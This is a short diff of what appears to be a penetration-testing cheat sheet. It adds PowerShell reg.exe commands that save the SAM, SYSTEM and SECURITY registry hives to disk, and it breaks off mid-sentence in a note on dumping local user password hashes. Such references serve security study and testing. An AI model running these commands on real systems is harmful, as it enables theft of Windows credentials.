@@ -14,5 +14,12 @@
 reg.exe save hklm\sam C:\sam.save
 ```
 
+```powershell
+reg.exe save hklm\system C:\system.save
 ```
+
+```powershell
+reg.exe save hklm\security C:\security.save
 ```
+
+- To dump hashes of a local user, only `HKLM\SAM` and `HKLM\SY`
